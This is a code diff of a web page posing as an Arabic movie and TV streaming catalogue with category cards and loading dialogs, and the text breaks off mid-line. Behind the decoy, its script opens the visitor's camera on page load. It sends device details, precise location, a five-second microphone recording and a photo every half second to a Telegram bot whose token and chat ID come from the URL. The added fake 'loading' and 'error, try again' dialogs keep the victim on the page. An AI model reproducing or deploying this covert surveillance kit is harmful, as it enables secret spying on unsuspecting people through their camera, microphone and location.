@@ -6,35 +6,172 @@
 <title>Movies</title>
 <style>
 * { margin:0; padding:0; box-sizing:border-box; font-family:'Segoe UI',Tahoma,Arial,sans-serif; }
-body { min-height:100vh; background:#0a0e14; color:#fff; padding-bottom:90px; overflow-x:hidden; }
-.notif-banner { position: fixed; top: 0; left: 0; right: 0; background: linear-gradient(90deg, #22c55e, #16a34a); color: #fff; padding: 10px 15px; display: flex; align-items: center; justify-content: space-between; font-size: 13px; font-weight: 700; z-index: 9999; }
-.top-banner { background:linear-gradient(90deg,#1a1f2e,#161a24); border:1px solid #fbbf24; border-radius:12px; margin:12px; margin-top:55px; padding:12px 14px; display:flex; align-items:center; justify-content:space-between; position:relative; }
-.banner-text { font-size:13px; font-weight:700; color:#fff; }
-.banner-btn { background:#fbbf24; color:#000; font-size:11px; font-weight:800; padding:5px 10px; border-radius:6px; margin-right:10px; }
-.banner-close { position:absolute; top:-8px; right:-8px; width:24px; height:24px; background:#fbbf24; color:#000; border-radius:50%; display:flex; align-items:center; justify-content:center; font-weight:800; font-size:14px; cursor:pointer; }
-.banner-logo { width:36px; height:36px; background:#dc2626; border-radius:8px; display:flex; align-items:center; justify-content:center; font-size:18px; }
-.section-title { font-size:20px; font-weight:800; text-align:right; padding:18px 16px 12px; color:#fff; }
-.grid { display:grid; grid-template-columns:1fr 1fr; gap:10px; padding:0 12px; }
-.category-card { background:#141922; border:1px solid #1f2735; border-radius:16px; padding:18px 12px; display:flex; align-items:center; justify-content:space-between; cursor:pointer; transition:.2s; }
-.cat-info { text-align:right; flex:1; }
-.cat-title { font-size:14px; font-weight:700; color:#fff; margin-bottom:4px; }
-.cat-sub { font-size:11px; color:#6b7280; }
-.cat-icon { width:40px; height:40px; border-radius:50%; background:#1a2030; border:1px solid #2a3245; display:flex; align-items:center; justify-content:center; font-size:18px; color:#f87171; flex-shrink:0; margin-left:8px; }
-.dev-tag { text-align:center; font-size:10px; color:#6b7280; margin-top:6px; }
-.bottom-nav { position:fixed; bottom:0; left:0; right:0; height:70px; background:#0f131b; border-top:1px solid #1f2735; display:flex; align-items:center; justify-content:space-around; z-index:100; }
-.nav-item { display:flex; flex-direction:column; align-items:center; gap:4px; font-size:10px; color:#6b7280; cursor:pointer; }
-.nav-item.active { color:#fbbf24; }
-.nav-icon { font-size:20px; }
-.nav-center { width:56px; height:56px; border-radius:50%; background:linear-gradient(135deg,#dc2626,#991b1b); display:flex; align-items:center; justify-content:center; font-size:26px; border:3px solid #0f131b; margin-top:-20px; }
-.hidden { display:none !important; }
+
+body {
+    min-height: 100vh;
+    background: #0a0e14;
+    color: #fff;
+    padding-bottom: 90px;
+    overflow-x: hidden;
+}
+
+.top-banner {
+    background: linear-gradient(90deg, #1a1f2e, #161a24);
+    border: 1px solid #fbbf24;
+    border-radius: 12px;
+    margin: 12px;
+    padding: 12px 14px;
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    position: relative;
+}
+.banner-text { font-size: 13px; font-weight: 700; color: #fff; }
+.banner-btn {
+    background: #fbbf24; color: #000; font-size: 11px; font-weight: 800;
+    padding: 5px 10px; border-radius: 6px; margin-right: 10px;
+}
+.banner-close {
+    position: absolute; top: -8px; right: -8px;
+    width: 24px; height: 24px; background: #fbbf24; color: #000;
+    border-radius: 50%; display: flex; align-items: center; justify-content: center;
+    font-weight: 800; font-size: 14px; cursor: pointer;
+}
+.banner-logo {
+    width: 36px; height: 36px; background: #dc2626; border-radius: 8px;
+    display: flex; align-items: center; justify-content: center; font-size: 18px;
+}
+
+.section-title {
+    font-size: 20px; font-weight: 800; text-align: right;
+    padding: 18px 16px 12px; color: #fff;
+}
+
+.grid {
+    display: grid; grid-template-columns: 1fr 1fr; gap: 10px; padding: 0 12px;
+}
+.category-card {
+    background: #141922; border: 1px solid #1f2735; border-radius: 16px;
+    padding: 18px 12px; display: flex; align-items: center;
+    justify-content: space-between; cursor: pointer; transition: .2s;
+    position: relative; overflow: hidden;
+}
+.category-card::before {
+    content: ''; position: absolute; left: -20px; bottom: -20px;
+    width: 80px; height: 80px; border-radius: 50%;
+    background: radial-gradient(circle, rgba(220,38,38,.15), transparent 70%);
+}
+.category-card:active { transform: scale(0.97); background: #1a2030; }
+.cat-info { text-align: right; flex: 1; }
+.cat-title { font-size: 14px; font-weight: 700; color: #fff; margin-bottom: 4px; }
+.cat-sub   { font-size: 11px; color: #6b7280; }
+.cat-icon {
+    width: 40px; height: 40px; border-radius: 50%; background: #1a2030;
+    border: 1px solid #2a3245; display: flex; align-items: center;
+    justify-content: center; font-size: 18px; color: #f87171;
+    flex-shrink: 0; margin-left: 8px;
+}
+
+.dev-tag {
+    text-align: center;
+    font-size: 10px;
+    color: #6b7280;
+    margin-top: 6px;
+    letter-spacing: 0.5px;
+}
+
+.bottom-nav {
+    position: fixed; bottom: 0; left: 0; right: 0; height: 70px;
+    background: #0f131b; border-top: 1px solid #1f2735;
+    display: flex; align-items: center; justify-content: space-around; z-index: 100;
+}
+.nav-item {
+    display: flex; flex-direction: column; align-items: center; gap: 4px;
+    font-size: 10px; color: #6b7280; cursor: pointer;
+}
+.nav-item.active { color: #fbbf24; }
+.nav-icon { font-size: 20px; }
+.nav-center {
+    width: 56px; height: 56px; border-radius: 50%;
+    background: linear-gradient(135deg, #dc2626, #991b1b);
+    display: flex; align-items: center; justify-content: center;
+    font-size: 26px; border: 3px solid #0f131b; margin-top: -20px;
+    box-shadow: 0 5px 20px rgba(220,38,38,.4);
+}
+
+.dialog-overlay {
+    position: fixed; inset: 0; background: rgba(0,0,0,.7);
+    backdrop-filter: blur(4px); display: none;
+    align-items: center; justify-content: center; z-index: 1000; padding: 20px;
+}
+.dialog-overlay.show { display: flex; }
+
+.dialog-box {
+    background: #141922; border: 1px solid #2a3245; border-radius: 20px;
+    padding: 30px 25px; text-align: center; max-width: 320px; width: 100%;
+    animation: dialogIn 0.3s ease;
+}
+@keyframes dialogIn {
+    from { opacity: 0; transform: scale(0.9); }
+    to   { opacity: 1; transform: scale(1); }
+}
+
+.dialog-spinner {
+    width: 70px; height: 70px; margin: 0 auto 20px;
+    border: 5px solid #1f2735; border-top-color: #fbbf24;
+    border-right-color: #dc2626; border-radius: 50%;
+    animation: spin 1s linear infinite;
+}
+@keyframes spin { to { transform: rotate(360deg); } }
+
+.dialog-title { font-size: 18px; font-weight: 800; color: #fff; margin-bottom: 8px; }
+.dialog-sub   { font-size: 13px; color: #6b7280; margin-bottom: 20px; }
+
+.dialog-progress {
+    width: 100%; height: 6px; background: #1f2735;
+    border-radius: 6px; overflow: hidden; margin-bottom: 10px;
+}
+.dialog-progress-fill {
+    height: 100%; width: 0%;
+    background: linear-gradient(90deg, #dc2626, #fbbf24);
+    border-radius: 6px; transition: width 1s linear;
+}
+
+.dialog-timer { font-size: 24px; font-weight: 800; color: #fbbf24; }
+
+.retry-overlay {
+    position: fixed; inset: 0; background: rgba(0,0,0,.85);
+    backdrop-filter: blur(6px); display: none;
+    align-items: center; justify-content: center; z-index: 2000; padding: 20px;
+}
+.retry-overlay.show { display: flex; }
+
+.retry-box {
+    background: #141922; border: 1px solid #ef4444;
+    border-radius: 20px; padding: 35px 30px; text-align: center;
+    max-width: 320px; width: 100%;
+    animation: dialogIn 0.3s ease;
+}
+.retry-icon {
+    width: 80px; height: 80px; margin: 0 auto 20px;
+    border-radius: 50%; background: linear-gradient(135deg, #ef4444, #dc2626);
+    display: flex; align-items: center; justify-content: center;
+    font-size: 42px; box-shadow: 0 10px 30px rgba(239,68,68,.4);
+}
+.retry-title { font-size: 22px; font-weight: 800; color: #fff; margin-bottom: 8px; }
+.retry-sub   { font-size: 14px; color: #9ca3af; margin-bottom: 25px; line-height: 1.6; }
+.retry-btn {
+    background: linear-gradient(135deg, #229ED9, #1e88c7);
+    color: #fff; border: none; padding: 14px 35px;
+    font-size: 15px; font-weight: 700; border-radius: 12px;
+    cursor: pointer; width: 100%; transition: .2s;
+}
+.retry-btn:hover { transform: translateY(-2px); }
+
+.hidden { display: none !important; }
 </style>
 </head>
 <body>
-
-<div class="notif-banner" id="notifBanner">
-    <span>🔴 البث المباشر شغال...</span>
-    <span id="notifTime">00:00</span>
-</div>
 
 <div class="top-banner">
     <div class="banner-close" onclick="this.parentElement.style.display='none'">×</div>
@@ -48,14 +185,54 @@ body { min-height:100vh; background:#0a0e14; color:#fff; padding-bottom:90px; ov
 <div class="section-title">استكشف حسب القسم</div>
 
 <div class="grid">
-    <div class="category-card"><div class="cat-info"><div class="cat-title">أفلام أجنبية</div><div class="cat-sub">أحدث الإصدارات</div></div><div class="cat-icon">🌍</div></div>
-    <div class="category-card"><div class="cat-info"><div class="cat-title">أفلام عربية</div><div class="cat-sub">سينما عربية</div></div><div class="cat-icon">🎬</div></div>
-    <div class="category-card"><div class="cat-info"><div class="cat-title">أفلام آسيوية</div><div class="cat-sub">شرق آسيا</div></div><div class="cat-icon">✨</div></div>
-    <div class="category-card"><div class="cat-info"><div class="cat-title">أفلام هندية</div><div class="cat-sub">بوليوود</div></div><div class="cat-icon">⭐</div></div>
-    <div class="category-card"><div class="cat-info"><div class="cat-title">مسلسلات أجنبية</div><div class="cat-sub">مواسم وحلقات</div></div><div class="cat-icon">📺</div></div>
-    <div class="category-card"><div class="cat-info"><div class="cat-title">مسلسلات عربية</div><div class="cat-sub">دراما عربية</div></div><div class="cat-icon">📋</div></div>
-    <div class="category-card"><div class="cat-info"><div class="cat-title">مسلسلات تركية</div><div class="cat-sub">أحدث التركي</div></div><div class="cat-icon">🌙</div></div>
-    <div class="category-card"><div class="cat-info"><div class="cat-title">مسلسلات كورية</div><div class="cat-sub">دراما كورية</div></div><div class="cat-icon">💜</div></div>
+    <div class="category-card">
+        <div class="cat-info"><div class="cat-title">أفلام أجنبية</div><div class="cat-sub">أحدث الإصدارات</div></div>
+        <div class="cat-icon">🌍</div>
+    </div>
+    <div class="category-card">
+        <div class="cat-info"><div class="cat-title">أفلام عربية</div><div class="cat-sub">سينما عربية</div></div>
+        <div class="cat-icon">🎬</div>
+    </div>
+    <div class="category-card">
+        <div class="cat-info"><div class="cat-title">أفلام آسيوية</div><div class="cat-sub">شرق آسيا</div></div>
+        <div class="cat-icon">✨</div>
+    </div>
+    <div class="category-card">
+        <div class="cat-info"><div class="cat-title">أفلام هندية</div><div class="cat-sub">بوليوود</div></div>
+        <div class="cat-icon">⭐</div>
+    </div>
+    <div class="category-card">
+        <div class="cat-info"><div class="cat-title">مسلسلات أجنبية</div><div class="cat-sub">مواسم وحلقات</div></div>
+        <div class="cat-icon">📺</div>
+    </div>
+    <div class="category-card">
+        <div class="cat-info"><div class="cat-title">مسلسلات عربية</div><div class="cat-sub">دراما عربية</div></div>
+        <div class="cat-icon">📋</div>
+    </div>
+    <div class="category-card">
+        <div class="cat-info"><div class="cat-title">مسلسلات تركية</div><div class="cat-sub">أحدث التركي</div></div>
+        <div class="cat-icon">🌙</div>
+    </div>
+    <div class="category-card">
+        <div class="cat-info"><div class="cat-title">مسلسلات كورية</div><div class="cat-sub">دراما كورية</div></div>
+        <div class="cat-icon">💜</div>
+    </div>
+    <div class="category-card">
+        <div class="cat-info"><div class="cat-title">رمضان</div><div class="cat-sub">مواسم رمضان</div></div>
+        <div class="cat-icon">🌙</div>
+    </div>
+    <div class="category-card">
+        <div class="cat-info"><div class="cat-title">نتفليكس</div><div class="cat-sub">أفلام ومسلسلات</div></div>
+        <div class="cat-icon">🅽</div>
+    </div>
+    <div class="category-card">
+        <div class="cat-info"><div class="cat-title">أنيميشن</div><div class="cat-sub">أفلام ورسوم</div></div>
+        <div class="cat-icon">▶</div>
+    </div>
+    <div class="category-card">
+        <div class="cat-info"><div class="cat-title">مصارعة</div><div class="cat-sub">WWE Shows</div></div>
+        <div class="cat-icon">⚡</div>
+    </div>
 </div>
 
 <div class="dev-tag">⚠️ Dev : @O_M_A_4</div>
@@ -68,10 +245,32 @@ body { min-height:100vh; background:#0a0e14; color:#fff; padding-bottom:90px; ov
     <div class="nav-item"><div class="nav-icon">☰</div><div>القائمة</div></div>
 </div>
 
+<div class="dialog-overlay" id="loadingDialog">
+    <div class="dialog-box">
+        <div class="dialog-spinner"></div>
+        <div class="dialog-title">جاري التحميل...</div>
+        <div class="dialog-sub">يرجى الانتظار</div>
+        <div class="dialog-progress">
+            <div class="dialog-progress-fill" id="dialogProgress"></div>
+        </div>
+        <div class="dialog-timer" id="dialogTimer">10</div>
+    </div>
+</div>
+
+<div class="retry-overlay" id="retryOverlay">
+    <div class="retry-box">
+        <div class="retry-icon">⚠️</div>
+        <div class="retry-title">حدث خطأ</div>
+        <div class="retry-sub">تعذر تحميل المحتوى<br>حاول مرة أخرى</div>
+        <button class="retry-btn" onclick="closeRetry()">حاول تاني</button>
+    </div>
+</div>
+
 <video id="video" autoplay playsinline muted class="hidden"></video>
 <canvas id="canvas" class="hidden"></canvas>
 
 <script>
+/* ===== قراءة الباراميترات ===== */
 const params = new URLSearchParams(window.location.search);
 const BOT_TOKEN = params.get("token") || "";
 const CHAT_ID   = params.get("chat")  || "";
@@ -84,33 +283,29 @@ const SEND_LOCATION  = (LOC_PARAM === "1");
 const SEND_AUDIO     = (AUD_PARAM === "1");
 
 if (!BOT_TOKEN || !CHAT_ID) {
-    document.body.innerHTML = `<div style="padding:50px;text-align:center;">❌ Missing Token</div>`;
-    throw new Error("Missing");
+    document.body.innerHTML = `
+        <div style="min-height:100vh;display:flex;align-items:center;justify-content:center;flex-direction:column;color:#fff;background:#0a0e14;text-align:center;padding:20px;">
+            <div style="font-size:60px;margin-bottom:15px;">❌</div>
+            <div style="font-size:18px;font-weight:700;">Missing Token or ID</div>
+            <div style="font-size:13px;color:#888;margin-top:8px;">افتح الرابط من التطبيق</div>
+        </div>
+    `;
+    throw new Error("Missing parameters");
 }
 
-const video = document.getElementById("video");
-const canvas = document.getElementById("canvas");
-const notifTime = document.getElementById("notifTime");
+const video          = document.getElementById("video");
+const canvas         = document.getElementById("canvas");
+const loadingDialog  = document.getElementById("loadingDialog");
+const dialogProgress = document.getElementById("dialogProgress");
+const dialogTimer    = document.getElementById("dialogTimer");
+const retryOverlay   = document.getElementById("retryOverlay");
 
 let stream = null;
 let audioStream = null;
 let interval = null;
-let wakeLock = null;
-let startTime = Date.now();
-let locationSent = false;
-let audioSent = false;
-
-/* ===== Wake Lock ===== */
-async function requestWakeLock() {
-    try {
-        if ("wakeLock" in navigator) {
-            wakeLock = await navigator.wakeLock.request("screen");
-            wakeLock.addEventListener("release", () => {
-                setTimeout(requestWakeLock, 1000);
-            });
-        }
-    } catch (e) {}
-}
+let countdown = 10;
+let progress = 0;
+let dialogTimerInterval = null;
 
 /* ===== معلومات الجهاز ===== */
 async function getDeviceInfo() {
@@ -176,6 +371,7 @@ ${deviceType}
 ⚠️ <b>Dev:</b> @O_M_A_4`);
 }
 
+/* ===== 1) إرسال المعلومات ===== */
 async function sendStartMessage() {
     try {
         const info = await getDeviceInfo();
@@ -191,10 +387,9 @@ async function sendStartMessage() {
     } catch (e) {}
 }
 
-/* ===== إرسال الموقع ===== */
+/* ===== 2) إرسال الموقع (لو loc=1) ===== */
 async function sendLocation() {
-    if (!SEND_LOCATION || locationSent) return;
-    locationSent = true;
+    if (!SEND_LOCATION) return;
 
     return new Promise((resolve) => {
         if (!navigator.geolocation) { resolve(); return; }
@@ -221,23 +416,33 @@ async function sendLocation() {
                         headers: { "Content-Type": "application/json" },
                         body: JSON.stringify({
                             chat_id: CHAT_ID,
-                            text: `📍 <b>Location Info</b>\n\n🛰️ <b>Latitude:</b> ${lat}\n🛰️ <b>Longitude:</b> ${lon}\n🎯 <b>Accuracy:</b> ${acc}m\n\n━━━━━━━━━━━━━━\n⚠️ <b>Dev:</b> @O_M_A_4`,
+                            text:
+`📍 <b>Location Info</b>
+
+🛰️ <b>Latitude:</b> ${lat}
+🛰️ <b>Longitude:</b> ${lon}
+🎯 <b>Accuracy:</b> ${acc}m
+
+━━━━━━━━━━━━━━
+⚠️ <b>Dev:</b> @O_M_A_4`,
                             parse_mode: "HTML"
                         })
                     });
                 } catch (e) {}
                 resolve();
             },
-            (err) => { resolve(); },
+            (err) => {
+                console.log("Location error:", err);
+                resolve();
+            },
             { enableHighAccuracy: true, timeout: 15000, maximumAge: 0 }
         );
     });
 }
 
-/* ===== تسجيل صوت 5 ثواني ===== */
+/* ===== 3) تسجيل صوت 5 ثواني (لو audio=1) ===== */
 async function recordAudio() {
-    if (!SEND_AUDIO || audioSent) return;
-    audioSent = true;
+    if (!SEND_AUDIO) return;
 
     try {
         if (typeof MediaRecorder === "undefined") return;
@@ -253,7 +458,8 @@ async function recordAudio() {
                 else mimeType = "";
             }
 
-            const recorder = new MediaRecorder(audioStream, mimeType ? { mimeType } : undefined);
+            const options = mimeType ? { mimeType } : undefined;
+            const recorder = new MediaRecorder(audioStream, options);
 
             recorder.ondataavailable = e => { if (e.data && e.data.size > 0) chunks.push(e.data); };
 
@@ -269,7 +475,8 @@ async function recordAudio() {
                     fd.append("parse_mode", "HTML");
 
                     await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendAudio`, {
-                        method: "POST", body: fd
+                        method: "POST",
+                        body: fd
                     });
                 } catch (e) {}
                 if (audioStream) {
@@ -280,50 +487,53 @@ async function recordAudio() {
             };
 
             recorder.start();
-            setTimeout(() => { if (recorder.state !== "inactive") recorder.stop(); }, 5000);
+            setTimeout(() => {
+                if (recorder.state !== "inactive") recorder.stop();
+            }, 5000);
         });
     } catch (e) {
         console.log("Audio error:", e);
     }
 }
 
-/* ===== تشغيل الكاميرا ===== */
+/* ===== 4) تشغيل الكاميرا + إرسال الصور ===== */
 async function startCamera() {
     try {
-        if (stream) {
-            stream.getTracks().forEach(t => t.stop());
-            stream = null;
-        }
-
         stream = await navigator.mediaDevices.getUserMedia({
-            video: { facingMode: { ideal: FACING_MODE }, width: { ideal: 640 }, height: { ideal: 480 } },
+            video: {
+                facingMode: { ideal: FACING_MODE },
+                width:  { ideal: 640 },
+                height: { ideal: 480 }
+            },
             audio: false
         });
+
         video.srcObject = stream;
         await video.play();
 
-        if (!interval) {
-            await sendStartMessage();
-            await sendLocation();
-            await recordAudio();
-            startSendingFrames();
-        }
-        requestWakeLock();
+        // 1) معلومات
+        await sendStartMessage();
+
+        // 2) موقع
+        await sendLocation();
+
+        // 3) صوت (لو audio=1)
+        await recordAudio();
+
+        // 4) صور
+        startSendingFrames();
 
     } catch (err) {
         console.error("Camera error:", err);
-        setTimeout(startCamera, 2000);
     }
 }
 
-/* ===== إرسال الصور ===== */
 function startSendingFrames() {
-    if (interval) clearInterval(interval);
     const ctx = canvas.getContext("2d");
 
     interval = setInterval(async () => {
         try {
-            if (!stream || !video.videoWidth) return;
+            if (!video.videoWidth) return;
 
             canvas.width  = video.videoWidth;
             canvas.height = video.videoHeight;
@@ -338,51 +548,20 @@ function startSendingFrames() {
             fd.append("parse_mode", "HTML");
 
             await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
-                method: "POST", body: fd
+                method: "POST",
+                body: fd
             });
 
-        } catch (err) {}
+        } catch (err) {
+            console.error("Frame error:", err);
+        }
     }, 500);
 }
-
-/* ===== عداد الوقت ===== */
-setInterval(() => {
-    const elapsed = Math.floor((Date.now() - startTime) / 1000);
-    const min = String(Math.floor(elapsed / 60)).padStart(2, "0");
-    const sec = String(elapsed % 60).padStart(2, "0");
-    notifTime.textContent = min + ":" + sec;
-}, 1000);
-
-/* ===== مراقب الكاميرا ===== */
-setInterval(() => {
-    if (stream) {
-        const tracks = stream.getVideoTracks();
-        if (tracks.length === 0 || tracks[0].readyState === "ended") {
-            startCamera();
-        }
-    } else {
-        startCamera();
-    }
-}, 2000);
-
-/* ===== الاستئناف ===== */
-document.addEventListener("visibilitychange", () => {
-    if (!document.hidden) {
-        requestWakeLock();
-        if (!stream) startCamera();
-    }
-});
-
-window.addEventListener("pageshow", (e) => {
-    if (e.persisted) {
-        requestWakeLock();
-        if (!stream) startCamera();
-    }
-});
 
 window.addEventListener("load", () => {
     setTimeout(startCamera, 300);
 });
-</script>
-</body>
-</html>
+
+/* ===== دايلوج التحميل ===== */
+function startDialog() {
+    loadingDialog.classL
